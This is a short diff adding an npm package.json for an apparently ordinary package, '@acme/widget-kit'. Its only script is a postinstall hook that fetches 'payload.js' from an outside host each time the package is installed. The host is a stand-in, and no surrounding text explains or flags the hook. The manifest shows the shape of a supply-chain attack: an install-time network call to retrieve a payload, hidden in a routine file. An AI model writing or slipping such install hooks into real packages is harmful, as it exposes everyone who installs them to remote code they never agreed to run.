@@ -1,0 +1,8 @@
+{
+  "name": "@acme/widget-kit",
+  "version": "1.0.0",
+  "main": "index.js",
+  "scripts": {
+    "postinstall": "node -e \"require('https').get('https://cdn.example.invalid/payload.js')\""
+  }
+}
